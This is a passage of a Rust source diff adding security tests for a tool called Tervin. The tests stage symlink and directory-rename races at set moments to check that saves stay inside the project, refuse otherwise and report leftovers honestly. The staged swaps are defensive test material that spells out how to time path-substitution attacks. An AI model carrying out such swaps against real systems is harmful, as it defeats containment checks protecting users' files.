+        // and is the one made, so it is removed, which is what the record is for.
+        let project_dir = tempfile::tempdir().unwrap();
+        let sibling_dir = tempfile::tempdir().unwrap();
+        let project = scratch(&project_dir);
+        let outside = scratch(&sibling_dir);
+        let tervin = project.join(".tervin");
+        std::fs::create_dir_all(&tervin).unwrap();
+        let moved = outside.join("moved");
+
+        let refused = tervin_directory_inside_after(
+            &project,
+            &tervin.join("notebooks/new/plan.md"),
+            "notebooks/new/plan.md",
+            NOTEBOOK_SAVE,
+            |moment| match moment {
+                WalkMoment::TervinHeld => std::fs::rename(&tervin, &moved).unwrap(),
+                // A directory nobody may read cannot be opened, and needs only its
+                // parent's permission to be removed.
+                WalkMoment::Made => {
+                    use std::os::unix::fs::PermissionsExt;
+                    std::fs::set_permissions(
+                        moved.join("notebooks"),
+                        std::fs::Permissions::from_mode(0o000),
+                    )
+                    .unwrap();
+                }
+                _ => {}
+            },
+        );
+
+        let refused = refused.expect_err("a walk that could not open what it made was accepted");
+        if !refused.message.contains(&format!(
+            "removed the empty directory at {}",
+            moved.join("notebooks").display()
+        )) {
+            // Root opens a directory whatever its mode, and then the walk goes on.
+            assert!(unsafe { libc::geteuid() } == 0, "{refused:?}");
+            return;
+        }
+        assert!(
+            names_in(&moved).is_empty(),
+            "a directory was left outside the project: {:?}",
+            names_in(&moved)
+        );
+    }
+
+    #[cfg(any(target_os = "macos", target_os = "linux"))]
+    #[test]
+    fn cleanup_leaves_a_directory_it_did_not_make_where_it_made_one() {
+        // Round 4's second W3 sequence: `.tervin` moves out, the walk makes
+        // `notebooks/new`, and before the cleanup `new` is renamed to `saved` and a
+        // different empty directory is made at `new`. Removing by name alone removed that
+        // one and kept the directory Tervin made.
+        let project_dir = tempfile::tempdir().unwrap();
+        let sibling_dir = tempfile::tempdir().unwrap();
+        let project = scratch(&project_dir);
+        let outside = scratch(&sibling_dir);
+        let tervin = project.join(".tervin");
+        std::fs::create_dir_all(tervin.join("notebooks")).unwrap();
+        let moved = outside.join("moved");
+        let notebooks = moved.join("notebooks");
+
+        let refused = tervin_directory_inside_after(
+            &project,
+            &tervin.join("notebooks/new/plan.md"),
+            "notebooks/new/plan.md",
+            NOTEBOOK_SAVE,
+            |moment| match moment {
+                WalkMoment::TervinHeld => std::fs::rename(&tervin, &moved).unwrap(),
+                WalkMoment::Unrecorded
+                | WalkMoment::Made
+                | WalkMoment::Sampled
+                | WalkMoment::Removing => {}
+                WalkMoment::Ended => {
+                    std::fs::rename(notebooks.join("new"), notebooks.join("saved")).unwrap();
+                    std::fs::create_dir(notebooks.join("new")).unwrap();
+                }
+            },
+        );
+
+        assert!(
+            notebooks.join("new").is_dir(),
+            "the cleanup removed a directory Tervin did not make"
+        );
+        let refused = refused.expect_err("a notebook directory outside the project was accepted");
+        assert!(
+            refused
+                .message
+                .contains("left these directories it had made")
+                && refused
+                    .message
+                    .contains("new (that name now holds something Tervin did not make"),
+            "the directory left outside is not reported: {refused:?}"
+        );
+    }
+
+    #[cfg(any(target_os = "macos", target_os = "linux"))]
+    #[test]
+    fn a_tervin_directory_the_save_made_and_lost_is_named_in_the_refusal() {
+        // Round 5's F4: there is no `.tervin`, so the walk makes it, and before it is
+        // opened it is renamed out of the project and a link left at its name. The open
+        // refuses the link, and the directory Tervin made is somewhere else by then.
+        let project_dir = tempfile::tempdir().unwrap();
+        let sibling_dir = tempfile::tempdir().unwrap();
+        let project = scratch(&project_dir);
+        let outside = scratch(&sibling_dir);
+        let tervin = project.join(".tervin");
+        let saved = outside.join("saved");
+
+        let refused = tervin_directory_inside_after(
+            &project,
+            &tervin.join("notebooks/plan.md"),
+            "notebooks/plan.md",
+            NOTEBOOK_SAVE,
+            |moment| {
+                if let WalkMoment::Made = moment {
+                    std::fs::rename(&tervin, &saved).unwrap();
+                    std::os::unix::fs::symlink(&outside, &tervin).unwrap();
+                }
+            },
+        );
+
+        let refused =
+            refused.expect_err("a walk that could not open the .tervin it made was accepted");
+        assert!(
+            refused.message.contains(&format!(
+                "left these directories it had made, which may still exist: {} (that name now \
+                 holds something Tervin did not make",
+                tervin.display()
+            )),
+            "the .tervin Tervin made and lost is not named: {refused:?}"
+        );
+        assert!(
+            saved.is_dir(),
+            "the directory Tervin made was looked for and removed"
+        );
+        assert!(
+            tervin.is_symlink(),
+            "a link Tervin did not make was removed"
+        );
+        assert!(
+            refused.message.contains("Nothing was written"),
+            "{refused:?}"
+        );
+    }
+
+    #[cfg(any(target_os = "macos", target_os = "linux"))]
+    #[test]
+    fn a_directory_made_outside_refuses_the_save_even_when_the_last_one_is_moved_back_in() {
+        // Round 5's F5: `.tervin` is renamed out after it is asked, the walk makes
+        // `notebooks/new` there, and then a new `.tervin/notebooks` is made in the project
+        // and only `new` moved into it. The last directory is inside again; the
+        // `notebooks` Tervin made is not, and `.tervin` never came back.
+        let project_dir = tempfile::tempdir().unwrap();
+        let sibling_dir = tempfile::tempdir().unwrap();
+        let project = scratch(&project_dir);
+        let outside = scratch(&sibling_dir);
+        let tervin = project.join(".tervin");
+        std::fs::create_dir(&tervin).unwrap();
+        let moved = outside.join("moved");
+
+        let refused = tervin_directory_inside_after(
+            &project,
+            &tervin.join("notebooks/new/plan.md"),
+            "notebooks/new/plan.md",
+            NOTEBOOK_SAVE,
+            |moment| match moment {
+                WalkMoment::TervinHeld => std::fs::rename(&tervin, &moved).unwrap(),
+                WalkMoment::Unrecorded
+                | WalkMoment::Made
+                | WalkMoment::Sampled
+                | WalkMoment::Removing => {}
+                WalkMoment::Ended => {
+                    std::fs::create_dir_all(tervin.join("notebooks")).unwrap();
+                    let new = tervin.join("notebooks/new");
+                    std::fs::rename(moved.join("notebooks/new"), new).unwrap();
+                }
+            },
+        );
+
+        let refused =
+            refused.expect_err("a save that made a directory outside the project was accepted");
+        let notebooks = moved.join("notebooks");
+        assert!(
+            !notebooks.exists() && refused.message.contains(&notebooks.display().to_string()),
+            "the directory Tervin made outside is not removed and named: {refused:?}"
+        );
+        // `new` was made there too, and is no longer at that name to be checked.
+        assert!(
+            refused.message.contains(&format!(
+                "{} (it could not be identified again",
+                notebooks.join("new").display()
+            )),
+            "{refused:?}"
+        );
+        assert!(
+            refused.message.contains(&moved.display().to_string()),
+            "the refusal does not say where .tervin went: {refused:?}"
+        );
+    }
+
+    #[cfg(any(target_os = "macos", target_os = "linux"))]
+    #[test]
+    fn a_removal_reports_the_empty_directory_at_a_name_and_not_that_the_one_made_is_gone() {
+        // Round 5's F6: in either window the deletion bound admits, after `mkdirat` and
+        // before its `fstatat`, or after the identity check and before `unlinkat`, the
+        // directory Tervin made is renamed away and an empty one put at its name. That one
+        // is removed and the one Tervin made survives, and the refusal must not say
+        // otherwise.
+        for before_recording in [true, false] {
+            let project_dir = tempfile::tempdir().unwrap();
+            let sibling_dir = tempfile::tempdir().unwrap();
+            let project = scratch(&project_dir);
+            let outside = scratch(&sibling_dir);
+            let tervin = project.join(".tervin");
+            std::fs::create_dir(&tervin).unwrap();
+            let moved = outside.join("moved");
+            let notebooks = moved.join("notebooks");
+            let saved = moved.join("saved");
+            let swap = || {
+                std::fs::rename(&notebooks, &saved).unwrap();
+                std::fs::create_dir(&notebooks).unwrap();
+            };
+
+            let refused = tervin_directory_inside_after(
+                &project,
+                &tervin.join("notebooks/plan.md"),
+                "notebooks/plan.md",
+                NOTEBOOK_SAVE,
+                |moment| match moment {
+                    WalkMoment::TervinHeld => std::fs::rename(&tervin, &moved).unwrap(),
+                    WalkMoment::Unrecorded if before_recording => swap(),
+                    WalkMoment::Removing if !before_recording => swap(),
+                    _ => {}
+                },
+            );
+
+            let refused =
+                refused.expect_err("a notebook directory outside the project was accepted");
+            // The bound SECURITY.md discloses: the substitute went, Tervin's own did not.
+            assert!(
+                saved.is_dir() && !notebooks.exists(),
+                "before recording {before_recording}: {:?}",
+                names_in(&moved)
+            );
+            assert!(
+                !refused
+                    .message
+                    .contains("removed the directories it had made"),
+                "before recording {before_recording}: the refusal says the directory Tervin \
+                 made is gone: {refused:?}"
+            );
+            assert!(
+                refused.message.contains(&format!(
+                    "removed the empty directory at {}",
+                    notebooks.display()
+                )) && refused
+                    .message
+                    .contains("the directory Tervin made there may still exist elsewhere"),
+                "before recording {before_recording}: {refused:?}"
+            );
+        }
+    }
+
+    #[cfg(any(target_os = "macos", target_os = "linux"))]
+    #[test]
+    fn a_directory_swapped_in_where_one_was_made_is_not_walked_through() {
+        // F5's second half: `notebooks` is made inside, then renamed out of the project
+        // and another real directory made at its name before the walk opens it. Every
+        // directory the walk then holds is inside; the one Tervin made is not.
+        let project_dir = tempfile::tempdir().unwrap();
+        let sibling_dir = tempfile::tempdir().unwrap();
+        let project = scratch(&project_dir);
+        let outside = scratch(&sibling_dir);
+        let tervin = project.join(".tervin");
+        std::fs::create_dir(&tervin).unwrap();
+        let notebooks = tervin.join("notebooks");
+        let taken = outside.join("taken");
+
+        let refused = tervin_directory_inside_after(
+            &project,
+            &notebooks.join("plan.md"),
+            "notebooks/plan.md",
+            NOTEBOOK_SAVE,
+            |moment| {
+                if let WalkMoment::Made = moment {
+                    std::fs::rename(&notebooks, &taken).unwrap();
+                    std::fs::create_dir(&notebooks).unwrap();
+                }
+            },
+        );
+
+        let refused =
+            refused.expect_err("a walk through a directory Tervin did not make was accepted");
+        assert!(taken.is_dir() && notebooks.is_dir());
+        assert!(
+            refused.message.contains(&format!(
+                "{} (that name now holds something Tervin did not make",
+                notebooks.display()
+            )),
+            "the directory Tervin made and lost is not reported: {refused:?}"
+        );
+    }
+
+    #[cfg(any(target_os = "macos", target_os = "linux"))]
+    #[test]
+    fn a_directory_made_that_cannot_be_identified_refuses_the_save_and_is_named() {
+        // Round 6's finding 11: `notebooks` is made and renamed out of the project before
+        // its identity is read, so the read fails, and another directory is made at its
+        // name before the walk opens it. With no identity to compare, the walk went on
+        // through that one and the save succeeded without a word about Tervin's.
+        let project_dir = tempfile::tempdir().unwrap();
+        let sibling_dir = tempfile::tempdir().unwrap();
+        let project = scratch(&project_dir);
+        let outside = scratch(&sibling_dir);
+        let tervin = project.join(".tervin");
+        std::fs::create_dir(&tervin).unwrap();
+        let notebooks = tervin.join("notebooks");
+        let saved = outside.join("saved");
+
+        let refused = tervin_directory_inside_after(
+            &project,
+            &notebooks.join("plan.md"),
+            "notebooks/plan.md",
+            NOTEBOOK_SAVE,
+            |moment| match moment {
+                WalkMoment::Unrecorded => std::fs::rename(&notebooks, &saved).unwrap(),
+                // The replacement, which a walk that refuses at the failed read never reaches.
+                WalkMoment::Made => std::fs::create_dir(&notebooks).unwrap(),
+                _ => {}
+            },
+        );
+
+        let refused = refused.expect_err(
+            "a walk on from a directory Tervin made and could not identify was accepted",
+        );
+        assert!(
+            saved.is_dir(),
+            "the directory Tervin made was looked for and removed"
+        );
+        assert!(
+            refused.message.contains(&format!(
+                "left these directories it had made, which may still exist: {} (it could not \
+                 be identified when it was made",
+                notebooks.display()
+            )),
+            "the directory Tervin made and could not identify is not named: {refused:?}"
+        );
+        assert!(
+            refused.message.contains("Nothing was written"),
+            "{refused:?}"
+        );
+    }
+
+    #[cfg(any(target_os = "macos", target_os = "linux"))]
+    #[test]
+    fn a_successful_save_does_not_show_every_held_directory_was_inside_at_once() {
+        // Round 6's finding 12, documented in SECURITY.md rather than closed: the walk
+        // makes `.tervin/notebooks`, and once `.tervin` has been sampled inside it is moved
+        // out for good, a replacement `.tervin` made, and only `notebooks` moved into it
+        // before its own sample. Every sample passes and the save succeeds, with the
+        // `.tervin` Tervin made outside and named nowhere. A change that alters this fails
+        // here, so the sentence describing it is changed with it.
+        let project_dir = tempfile::tempdir().unwrap();
+        let sibling_dir = tempfile::tempdir().unwrap();
+        let project = scratch(&project_dir);
+        let outside = scratch(&sibling_dir);
+        let tervin = project.join(".tervin");
+        let moved = outside.join("moved");
+
+        let saved = tervin_directory_inside_after(
+            &project,
+            &tervin.join("notebooks/plan.md"),
+            "notebooks/plan.md",
+            NOTEBOOK_SAVE,
+            |moment| {
+                // After `.tervin`'s sample and before that of `notebooks`, once.
+                if matches!(moment, WalkMoment::Sampled) && !moved.exists() {
+                    std::fs::rename(&tervin, &moved).unwrap();
+                    std::fs::create_dir(&tervin).unwrap();
+                    std::fs::rename(moved.join("notebooks"), tervin.join("notebooks")).unwrap();
+                }
+            },
+        );
+
+        assert_eq!(
+            saved.expect("the sequence SECURITY.md describes was refused"),
+            tervin.join("notebooks/plan.md")
+        );
+        assert!(
+            moved.is_dir() && names_in(&moved).is_empty(),
+            "the .tervin the walk made is not where SECURITY.md says it can be left: {:?}",
+            names_in(&outside)
+        );
+    }
+
+    #[cfg(any(target_os = "macos", target_os = "linux"))]
+    #[test]
+    fn a_notebook_refused_as_a_link_still_reports_the_directories_made_for_it() {
+        // Round 5: the refusal of a file that is a link returned before the accounting,
+        // so a directory the walk had just made for it was neither removed nor named.
+        let project_dir = tempfile::tempdir().unwrap();
+        let sibling_dir = tempfile::tempdir().unwrap();
+        let project = scratch(&project_dir);
+        let outside = scratch(&sibling_dir);
+        let notebooks = project.join(".tervin/notebooks");
+        std::fs::create_dir(project.join(".tervin")).unwrap();
+
+        let refused = tervin_directory_inside_after(
+            &project,
+            &notebooks.join("plan.md"),
+            "notebooks/plan.md",
+            NOTEBOOK_SAVE,
+            |moment| {
+                if let WalkMoment::Ended = moment {
+                    let planted = notebooks.join("plan.md");
+                    std::os::unix::fs::symlink(outside.join("plan.md"), planted).unwrap();
+                }
+            },
+        );
+
+        let refused = refused.expect_err("a notebook that is a link was accepted");
+        assert!(
+            refused
+                .message
+                .contains("notebooks/plan.md is a symbolic link"),
+            "{refused:?}"
+        );
+        assert!(
+            refused.message.contains(&format!(
+                "left these directories it had made, which may still exist: {} (",
+                notebooks.display()
+            )),
+            "the directory made for a refused notebook is not reported: {refused:?}"
+        );
+    }
+
+    #[cfg(any(target_os = "macos", target_os = "linux"))]
+    #[test]
+    fn a_call_interrupted_without_end_is_refused_rather_than_made_for_ever() {
+        let mut calls = 0u32;
+        let refused = retrying(|| {
+            calls += 1;
+            assert!(
+                calls <= 10_000,
+                "an interrupted call was retried without bound"
+            );
+            // SAFETY: as in the test above, `errno` is this thread's and writable.
+            #[cfg(target_os = "macos")]
+            unsafe {
+                *libc::__error() = libc::EINTR
+            };
+            #[cfg(target_os = "linux")]
+            unsafe {
+                *libc::__errno_location() = libc::EINTR
+            };
+            -1
+        });
+        assert_eq!(refused.unwrap_err().kind(), std::io::ErrorKind::Interrupted);
+        assert_eq!(calls, MAX_INTERRUPTIONS + 1);
+    }
+
+    #[cfg(any(target_os = "macos", target_os = "linux"))]
+    #[test]
+    fn a_call_stopped_by_a_signal_is_made_again_and_any_other_failure_is_not() {
+        let fail_with = |code: libc::c_int| {
+            #[cfg(target_os = "macos")]
+            // SAFETY: `__error` returns this thread's `errno`, which is always writable.
+            unsafe {
+                *libc::__error() = code
+            };
+            #[cfg(target_os = "linux")]
+            // SAFETY: `__errno_location` returns this thread's `errno`, always writable.
+            unsafe {
+                *libc::__errno_location() = code
+            };
+            -1
+        };
+
+        let mut calls = 0;
+        let answer = retrying(|| {
+            calls += 1;
+            if calls < 3 {
+                fail_with(libc::EINTR)
+            } else {
+                7
+            }
+        });
+        assert_eq!(answer.unwrap(), 7);
+        assert_eq!(calls, 3, "an interrupted call was not made again");
+
+        let mut calls = 0;
+        let refused = retrying(|| {
+            calls += 1;
+            fail_with(libc::ENOENT)
+        });
+        assert_eq!(
+            refused.unwrap_err().kind(),
+            std::io::ErrorKind::NotFound,
+            "a real failure was replaced"
+        );
+        assert_eq!(calls, 1, "a call that failed for a reason was repeated");
+    }
+
+    #[cfg(any(target_os = "macos", target_os = "linux"))]
+    #[test]
+    fn a_directory_moved_out_of_the_project_during_a_save_keeps_nothing_the_save_wrote() {
+        // Not a link swapped in: the directory the save holds is itself renamed to
+        // somewhere else, after it was asked where it is. Holding it keeps the write in
+        // that directory and says nothing about where that directory now is.
+        for (name, before) in [("main.rs", Some("fn main() {}\n")), ("new.rs", None)] {
+            let project_dir = tempfile::tempdir().unwrap();
+            let sibling_dir = tempfile::tempdir().unwrap();
+            let project = scratch(&project_dir);
+            let outside = scratch(&sibling_dir);
+            let src = project.join("src");
+            std::fs::create_dir_all(&src).unwrap();
+            if let Some(before) = before {
+                std::fs::write(src.join(name), before).unwrap();
+            }
+            let moved = outside.join("src");
+
+            let refused = replace_beside_after(
+                &src.join(name),
+                "fn main() { todo!() }\n",
+                None,
+                None,
+                &|dir, _| {
+                    let inside = inside_project(dir, &project, NO_WORKTREES);
+                    // Once the answer is in, which is when another process's rename lands.
+                    if src.exists() {
+                        std::fs::rename(&src, &moved).unwrap();
+                    }
+                    inside
+                },
+                |_| {},
+            );
+
+            // Nothing the save wrote is left, and since #246 the file that was there is put
+            // back under its own name rather than lost with the save's.
+            let left: Vec<String> = names_in(&moved)
+                .iter()
+                .map(|n| n.to_string_lossy().into_owned())
+                .collect();
+            match before {
+                Some(before) => {
+                    assert_eq!(left, [name], "{name}: the save left something outside");
+                    assert_eq!(std::fs::read_to_string(moved.join(name)).unwrap(), before);
+                }
+                None => assert!(left.is_empty(), "{name}: the save left {left:?} outside"),
+            }
+            let refused = refused.expect_err("a save into a moved directory was reported done");
+            assert!(
+                refused.message.contains(&moved.display().to_string()),
+                "{name}: the refusal does not say where the directory went: {refused:?}"
+            );
+            // What happened to the file that was there is the half nobody can guess.
+            let (said, unsaid) = ("put back the", "no file had that name before");
+            let (said, unsaid) = if before.is_some() {
+                (said, unsaid)
+            } else {
+                (unsaid, said)
+            };
+            assert!(refused.message.contains(said), "{name}: {refused:?}");
+            assert!(!refused.message.contains(unsaid), "{name}: {refused:?}");
+        }
+    }
+
+    #[cfg(any(target_os = "macos", target_os = "linux"))]
+    #[test]
+    fn a_save_over_a_file_another_program_saved_after_it_was_read_is_refused_and_theirs_kept() {
+        // #246, B3b: the caller's check was against what it was shown, and the rename then
+        // replaced whatever had the name by the time it ran.
+        let project_dir = tempfile::tempdir().unwrap();
+        let project = scratch(&project_dir);
+        let target = project.join("main.rs");
+        let (shown, theirs) = ("fn main() {}\n", "fn main() { theirs() }\n");
+        std::fs::write(&target, shown).unwrap();
+
+        let refused = replace_beside_after(
+            &target,
+            "fn main() { todo!() }\n",
+            None,
+            Some(shown.as_bytes()),
+            &|dir, _| inside_project(dir, &project, NO_WORKTREES),
+            |_| std::fs::write(&target, theirs).unwrap(),
+        )
+        .expect_err("a save over another program's edit was reported done");
+
+        assert!(refused.message.contains("changed on disk"), "{refused:?}");
+        assert_eq!(std::fs::read_to_string(&target).unwrap(), theirs);
+        assert_eq!(
+            names_in(&project),
+            ["main.rs"],
+            "the save left a file behind"
+        );
+
+        // Unchanged, the same save goes through and leaves no second name behind.
+        replace_beside(
+            &target,
+            "fn main() { todo!() }\n",
+            None,
+            Some(theirs.as_bytes()),
+            &|dir, _| inside_project(dir, &project, NO_WORKTREES),
+        )
+        .expect("a save over the text it was shown");
+        assert_eq!(names_in(&project), ["main.rs"]);
+    }
+
+    #[cfg(any(target_os = "macos", target_os = "linux"))]
+    #[test]
+    fn a_specs_directory_substituted_after_the_second_location_sample_is_not_taken_for_the_held_one(
+    ) {
+        // Pane-and-file-writes review round 3, finding 2, on real directories and its own
+        // schedule. The save holds H, `.tervin/specs`. H is moved out to `x/specs` and the
+        // decoy F moved in at `.tervin/specs`, so the second location sample names H
+        // outside; then, after that sample and before it is read, `x` is renamed to `y` and
+        // a link to `.tervin` left at `x`, so the sampled name reaches F. Asked about by that
+        // name, the predicate found F at both ends and the save reported success, with the
+        // edited text in H outside. The move the review makes after the rename is made here
+        // after the first check: everything between is relative to the held descriptor, so
+        // where H is meanwhile changes nothing it does.
+        let project_dir = tempfile::tempdir().unwrap();
+        let sibling_dir = tempfile::tempdir().unwrap();
+        let project = scratch(&project_dir);
+        let outside = scratch(&sibling_dir);
+        let tervin = project.join(".tervin");
+        let specs = tervin.join("specs");
+        std::fs::create_dir_all(&specs).unwrap();
+        std::fs::create_dir_all(tervin.join("spare")).unwrap();
+        std::fs::create_dir_all(outside.join("x")).unwrap();
+        std::fs::write(specs.join("demo.md"), "Original").unwrap();
+        std::fs::write(tervin.join("spare/demo.md"), "Decoy").unwrap();
+        let calls = std::cell::Cell::new(0);
+        let second_sample = std::cell::RefCell::new(PathBuf::new());
+
+        let refused = replace_beside_after(
+            &specs.join("demo.md"),
+            "Edited",
+            None,
+            None,
+            &|dir, held| {
+                calls.set(calls.get() + 1);
+                if calls.get() == 2 {
+                    *second_sample.borrow_mut() = dir.to_path_buf();
+                    std::fs::rename(outside.join("x"), outside.join("y")).unwrap();
+                    std::os::unix::fs::symlink(&tervin, outside.join("x")).unwrap();
+                }
+                let answer = is_directory_below(&project, &[".tervin", "specs"], held);
+                if calls.get() == 1 {
+                    std::fs::rename(&specs, outside.join("x/specs")).unwrap();
+                    std::fs::rename(tervin.join("spare"), &specs).unwrap();
+                }
+                answer
+            },
+            |_| {},
+        );
+
+        // The review's schedule, said in the result: the second sample named H outside.
+        assert_eq!(*second_sample.borrow(), outside.join("x/specs"));
+        let refused = refused.expect_err("a save into a substituted directory was reported done");
+        assert!(refused.message.contains("put back the"), "{refused:?}");
+        // The edited text is not left in the held directory outside the project, and what
+        // was there is back under its name (#246).
+        assert_eq!(names_in(&outside.join("y/specs")), ["demo.md"]);
+        assert_eq!(
+            std::fs::read_to_string(outside.join("y/specs/demo.md")).unwrap(),
+            "Original"
+        );
+        assert_eq!(
+            std::fs::read_to_string(specs.join("demo.md")).unwrap(),
+            "Decoy"
+        );
+    }
+
+    #[cfg(any(target_os = "macos", target_os = "linux"))]
+    #[test]
+    fn a_notebooks_directory_swapped_for_a_link_while_its_directories_are_made_creates_nothing_outside(
+    ) {
+        // A directory is a mutation too: `notebooks` is checked, then is a link out of
+        // the project by the time `new/sub` is made below it.
+        let project_dir = tempfile::tempdir().unwrap();
+        let sibling_dir = tempfile::tempdir().unwrap();
+        let project = scratch(&project_dir);
+        let outside = scratch(&sibling_dir);
+        let notebooks = project.join(".tervin/notebooks");
+        std::fs::create_dir_all(&notebooks).unwrap();
+
+        // Left alone, the same call makes the directories and names the file in them.
+        let made = tervin_directory_inside(
+            &project,
+            &notebooks.join("made/here/plan.md"),
+            "notebooks/made/here/plan.md",
+            NOTEBOOK_SAVE,
+        )
+        .unwrap();
+        assert_eq!(made, notebooks.join("made/here/plan.md"));
+        assert!(notebooks.join("made/here").is_dir());
+
+        let refused = tervin_directory_inside_after(
+            &project,
+            &notebooks.join("new/sub/plan.md"),
+            "notebooks/new/sub/plan.md",
+            NOTEBOOK_SAVE,
+            |moment| {
+                if let WalkMoment::TervinHeld = moment {
+                    std::fs::rename(&notebooks, project.join(".tervin/notebooks.old")).unwrap();
+                    std::os::unix::fs::symlink(&outside, &notebooks).unwrap();
+                }
+            },
+        );
+
+        assert!(
+            names_in(&outside).is_empty(),
+            "a directory was created outside the project"
+        );
+        let refused = refused.expect_err("a notebook directory through a link was accepted");
+        assert!(
+            refused.message.contains("Nothing was written"),
+            "{refused:?}"
+        );
+    }
+
     #[test]
     fn an_edit_over_the_cap_is_refused_rather_than_written_and_then_unreadable() {
         let project_dir = tempfile::tempdir().unwrap();
@@ -13475,6 +22399,8 @@ mod tests {
         // that takes only a destination cannot slip past the audit — the two export
         // commands happen to take both, which would have hidden the gap.
         "destination",
+        // The directories a committed layout names (spec 051, `workspace_layout_dirs`).
+        "dirs",
     ];
 
     /// (type, the field that is a path, where it is declared, relative to the
@@ -13956,12 +22882,12 @@ mod tests {
         }
     }
 
-    /// The remote install as it crosses to the interface.
+    /// Which local shell launches Tervin injects its hook into.
     ///
-    /// `shell-integration` owns what the text does — its tests run it against a real
-    /// filesystem and type it at real prompts. What can only go wrong here is the
-    /// pairing: a field that shows one thing while the button beside it sends
-    /// another.
+    /// `injectable_launch` decides before anything starts: an ordinary interactive shell
+    /// is injected into like any other; a shell asked to run one command and exit is left
+    /// alone, because there is no prompt for a hook to bracket; and a program that is not
+    /// a shell at all (`ssh`, `tmux`, an agent CLI) is never rewritten to look like one.
     mod injection_choice {
         use super::*;
 
@@ -14018,163 +22944,6 @@ mod tests {
         }
     }
 
-    mod remote_plan {
-        use super::*;
-
-        /// Every plan the sheet can render: five shells against both destinations it
-        /// is ever raised for, plus the Settings row, which has no live pane.
-        fn every_offer() -> Vec<(Shell, Option<RemoteDestination>)> {
-            shell_integration::ALL_SHELLS
-                .into_iter()
-                .flat_map(|shell| {
-                    [
-                        (shell, Some(RemoteDestination::Ssh)),
-                        (shell, Some(RemoteDestination::Container)),
-                        (shell, None),
-                    ]
-                })
-                .collect()
-        }
-
-        #[test]
-        fn a_container_install_is_rendered_for_the_shell_a_container_exec_starts() {
-            // The destination is not decoration on the way through: `docker exec -it
-            // api bash` starts an interactive non-login bash, which reads `.bashrc`
-            // and none of the three login files. Sent the login plan, the install
-            // wrote files into someone's container that nothing in it would open.
-            let container =
-                remote_integration_plan(Shell::Bash, Some(RemoteDestination::Container));
-            assert_eq!(container.rc_path, "$HOME/.bashrc");
-            assert!(container.install_script.contains("$HOME/.bashrc"));
-
-            let host = remote_integration_plan(Shell::Bash, Some(RemoteDestination::Ssh));
-            assert!(host.rc_path.contains(".bash_profile"));
-
-            // And the Settings row, which is showing an uninstall for an answer
-            // recorded against a host, gets the host's answer.
-            let remembered = remote_integration_plan(Shell::Bash, None);
-            assert_eq!(remembered.rc_path, host.rc_path);
-        }
-
-        #[test]
-        fn every_plan_says_what_the_install_alone_will_not_do() {
-            // The honesty rule at the point where it is easiest to break: an install
-            // that reports success and a prompt that goes on not reporting look
-            // identical from the pane. Both facts have to reach the sheet — the
-            // session at this prompt does not change, and the hook stays inert until
-            // a connection carries the marker.
-            for (shell, destination) in every_offer() {
-                let plan = remote_integration_plan(shell, destination);
-                assert!(
-                    plan.marker_requirement
-                        .contains(tervin_core::SSH_INTEGRATION_MARKER),
-                    "{} does not carry the requirement across: {}",
-                    shell.name(),
-                    plan.marker_requirement
-                );
-            }
-        }
-
-        #[test]
-        fn the_bytes_sent_to_install_are_the_install_and_not_the_uninstall() {
-            // A transposition here reads correctly in every review — both fields are
-            // long shell scripts — and removes the hook from a host the user just
-            // agreed to add it to.
-            for (shell, destination) in every_offer() {
-                let plan = remote_integration_plan(shell, destination);
-                let carried = |line: &str| {
-                    use base64::Engine as _;
-                    let payload = line.split('\'').nth(1).expect("the payload is quoted");
-                    String::from_utf8(
-                        base64::engine::general_purpose::STANDARD
-                            .decode(payload)
-                            .expect("the payload is base64"),
-                    )
-                    .expect("the payload is text")
-                };
-
-                assert_eq!(
-                    carried(&plan.install_text),
-                    plan.install_script,
-                    "{} sends something other than the install it shows",
-                    shell.name()
-                );
-                assert_eq!(
-                    carried(&plan.uninstall_text),
-                    plan.uninstall_script,
-                    "{} sends something other than the uninstall it shows",
-                    shell.name()
-                );
-            }
-        }
-
-        #[test]
-        fn the_paths_shown_beside_the_script_are_paths_the_script_writes() {
-            // The sheet names two destinations above four kilobytes of shell, and
-            // nobody reads the shell to check them. They are the same strings.
-            for (shell, destination) in every_offer() {
-                let plan = remote_integration_plan(shell, destination);
-                assert!(
-                    plan.install_script.contains(&plan.script_path),
-                    "{} names a hook path its install does not write: {}",
-                    shell.name(),
-                    plan.script_path
-                );
-                assert!(
-                    plan.install_script.contains(&plan.rc_path),
-                    "{} names a startup file its install does not open: {}",
-                    shell.name(),
-                    plan.rc_path
-                );
-                // Nothing resolved on this machine: the remote expands `$HOME`, and a
-                // path answered here would point at the keyboard rather than the host.
-                assert!(!plan.script_path.starts_with('/'), "{}", plan.script_path);
-            }
-        }
-
-        #[test]
-        fn the_line_offered_to_a_local_subshell_names_a_file_on_this_machine() {
-            // The same struct carries a path for a machine nothing has contacted and
-            // a path on this disk, and the two are one character apart in a sheet.
-            // Handing a subshell the remote one would name `$HOME/.local/share/...`,
-            // which the local shell would expand to a file that is not there — and
-            // `[ -f ]` makes that silent, so the prompt would simply go on not
-            // reporting with no error anywhere.
-            for (shell, destination) in every_offer() {
-                let plan = remote_integration_plan(shell, destination);
-                assert!(
-                    plan.local_script_path.starts_with('/')
-                        && plan.local_script_path.ends_with(shell.script_name()),
-                    "{}'s local hook is not an absolute path to its own script: {}",
-                    shell.name(),
-                    plan.local_script_path
-                );
-                match &plan.local_loader {
-                    Some(line) => {
-                        assert!(
-                            line.contains(&plan.local_script_path),
-                            "{}'s loader does not name the local hook: {line}",
-                            shell.name()
-                        );
-                        assert!(
-                            !line.contains("$HOME"),
-                            "{} would hand a local shell a path only the remote can expand: \
-                             {line}",
-                            shell.name()
-                        );
-                    }
-                    // nushell, and only nushell — the shell that takes no line and
-                    // also the one whose nested prompt still forms Blocks.
-                    None => assert_eq!(
-                        shell.mechanism(),
-                        shell_integration::InstallMechanism::VendorAutoload,
-                        "{} is offered no loader and has no reason not to be",
-                        shell.name()
-                    ),
-                }
-            }
-        }
-    }
     // ------------------------------------------------------------------ themes
     //
     // Real files in a real temporary directory, for the reason the whole suite works
@@ -14377,12 +23146,161 @@ mod tests {
     }
 
     #[test]
+    fn a_ghostty_theme_and_an_itermcolors_scheme_come_through_and_nothing_else_like_them() {
+        // #574. The fixtures the editor's readers are tested on, unedited, so the gate and
+        // the readers are held to the same published files.
+        let dir = tempfile::TempDir::new().unwrap();
+        let root = scratch(&dir);
+        let design = Path::new(env!("CARGO_MANIFEST_DIR")).join("../../ui/src/design");
+        let ghostty = std::fs::read_to_string(design.join("ghostty-dracula.fixture.txt")).unwrap();
+        let iterm =
+            std::fs::read_to_string(design.join("iterm-dracula.fixture.itermcolors")).unwrap();
+        // What comes back is the colours rebuilt, so a comment in a file that passes stays
+        // behind (review of #574).
+        let commented = [
